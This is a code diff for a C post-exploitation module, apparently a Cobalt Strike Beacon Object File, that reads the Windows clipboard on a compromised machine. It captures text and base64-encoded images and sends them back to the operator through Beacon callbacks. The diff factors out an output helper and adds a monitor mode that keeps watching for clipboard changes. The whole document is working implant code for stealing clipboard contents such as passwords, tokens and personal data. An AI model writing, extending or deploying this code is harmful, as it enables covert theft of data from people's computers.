@@ -1,14 +1,28 @@
 #include <windows.h> 
 #include "beacon.h"
 
-VOID CaptureClipboard(int captureImg) {
+VOID OutputClipboard(const wchar_t* pWide) {
+    int utf8Len = WideCharToMultiByte(CP_UTF8, 0, pWide, -1, NULL, 0, NULL, NULL);
+    char* utf8Buf = (char*)HeapAlloc(GetProcessHeap(), HEAP_ZERO_MEMORY, utf8Len + 2);
+    if (!utf8Buf) return;
+
+    WideCharToMultiByte(CP_UTF8, 0, pWide, -1, utf8Buf, utf8Len, NULL, NULL);
+    utf8Buf[utf8Len - 1] = '\n';
+    utf8Buf[utf8Len] = '\0';
+
+    BeaconPrintf(CALLBACK_OUTPUT, "[+] Retrieved clipboard contents (%d bytes):\n\n", utf8Len);
+    BeaconOutput(CALLBACK_OUTPUT, utf8Buf, utf8Len);
+    HeapFree(GetProcessHeap(), 0, utf8Buf);
+}
+
+VOID CaptureClipboard(int monitor) {
 
     if (!OpenClipboard(NULL)) {
         BeaconPrintf(CALLBACK_ERROR, "[-] Failed to open clipboard: %lu\n", GetLastError());
         return;
     }
     
-    // UTF-16
+    // Unicode
     if (IsClipboardFormatAvailable(CF_UNICODETEXT)){
         
         HANDLE hData = GetClipboardData(CF_UNICODETEXT);
@@ -25,18 +39,7 @@ VOID CaptureClipboard(int captureImg) {
             return;
         }
         
-        int utf8Len = WideCharToMultiByte(CP_UTF8, 0, pWide, -1, NULL, 0, NULL, NULL);
-        char* utf8Buf = (char*)HeapAlloc(GetProcessHeap(), HEAP_ZERO_MEMORY, utf8Len + 2);
-        if (utf8Buf) {
-            WideCharToMultiByte(CP_UTF8, 0, pWide, -1, utf8Buf, utf8Len, NULL, NULL);
-            utf8Buf[utf8Len - 1] = '\n';
-            utf8Buf[utf8Len] = '\0';
-            BeaconPrintf(CALLBACK_OUTPUT, "[+] Retrieved clipboard contents (%d bytes):\n\n", utf8Len);
-            BeaconOutput(CALLBACK_OUTPUT, utf8Buf, utf8Len);
-            BeaconWakeup();
-            HeapFree(GetProcessHeap(), 0, utf8Buf);
-        }
-
+        OutputClipboard(pWide); 
         GlobalUnlock(hData);
     }
 
@@ -62,17 +65,7 @@ VOID CaptureClipboard(int captureImg) {
         wchar_t* pWide = (wchar_t*)HeapAlloc(GetProcessHeap(), HEAP_ZERO_MEMORY, wLen * sizeof(wchar_t));
         if (pWide) {
             MultiByteToWideChar(CP_ACP, 0, pText, -1, pWide, wLen);
-            int utf8Len = WideCharToMultiByte(CP_UTF8, 0, pWide, -1, NULL, 0, NULL, NULL);
-            char* utf8Buf = (char*)HeapAlloc(GetProcessHeap(), HEAP_ZERO_MEMORY, utf8Len + 2);
-            if (utf8Buf) {
-                WideCharToMultiByte(CP_UTF8, 0, pWide, -1, utf8Buf, utf8Len, NULL, NULL);
-                utf8Buf[utf8Len - 1] = '\n';
-                utf8Buf[utf8Len] = '\0';
-                BeaconPrintf(CALLBACK_OUTPUT, "[+] Retrieved clipboard contents (%d bytes):\n\n", utf8Len);
-                BeaconOutput(CALLBACK_OUTPUT, utf8Buf, utf8Len);
-                BeaconWakeup();
-                HeapFree(GetProcessHeap(), 0, utf8Buf);
-            }
+            OutputClipboard(pWide); 
             HeapFree(GetProcessHeap(), 0, pWide);
         }
 
@@ -80,7 +73,16 @@ VOID CaptureClipboard(int captureImg) {
     }
 
     // Image, encoded as base64 BMP
-    else if (IsClipboardFormatAvailable(CF_DIB) && captureImg != 0){
+    else if (IsClipboardFormatAvailable(CF_DIB)){
+        
+        // Capturing images does not work well with async execution, as the large amount of data blocks 
+        // BeaconOutput and subsequently prevents BeaconWakeup from being called, resulting in the data 
+        // to be sent back only on the next checkin.
+        if (monitor){
+            BeaconPrintf(CALLBACK_OUTPUT, "[-] Monitor mode does not support retrieval of images from the clipboard.\n"); 
+            CloseClipboard(); 
+            return; 
+        }
 
         HANDLE hData = GetClipboardData(CF_DIB);
         if (!hData){
@@ -147,7 +149,7 @@ VOID CaptureClipboard(int captureImg) {
             b64Buf[j] = '\n';
             b64Buf[j + 1] = '\0';
 
-            BeaconPrintf(CALLBACK_OUTPUT, "[+] Retrieved clipboard contents:\n");
+            BeaconPrintf(CALLBACK_OUTPUT, "[+] Retrieved clipboard contents (%d bytes):\n", totalSize);
             BeaconPrintf(CALLBACK_OUTPUT, "[+] Decode image using: echo -n \"<base64>\" | base64 -d > clipboard.bmp\n\n");
             BeaconOutput(CALLBACK_OUTPUT, b64Buf, (int)(j + 1));
             HeapFree(GetProcessHeap(), 0, b64Buf);
@@ -166,11 +168,11 @@ VOID CaptureClipboard(int captureImg) {
 VOID go(char* args, int argc) {
     
     datap parser;
+    HANDLE hStop = BeaconGetStopJobEvent();  
     
     BeaconDataParse(&parser, args, argc); 
+    int monitor = BeaconDataInt(&parser); 
     int interval = BeaconDataInt(&parser); 
-    int captureImg = BeaconDataInt(&parser); 
-    HANDLE hStop = BeaconGetStopJobEvent();  
     
     DWORD status = {0}; 
     DWORD prev = {0}; 
@@ -182,7 +184,11 @@ VOID go(char* args, int argc) {
         if (curr != prev) {
             prev = curr;  
             BeaconPrintf(CALLBACK_OUTPUT, "[+] Clipboard change detected.\n"); 
-            CaptureClipboard(captureImg); 
+            CaptureClipboard(monitor); 
+
+            if (!monitor)
+                break; 
+
             BeaconWakeup(); 
         } 
         
@@ -194,6 +200,7 @@ VOID go(char* args, int argc) {
 
     } while (TRUE); 
 
+    BeaconPrintf(CALLBACK_OUTPUT, "\n[+] BOF execution completed.\n"); 
     return; 
 }
 
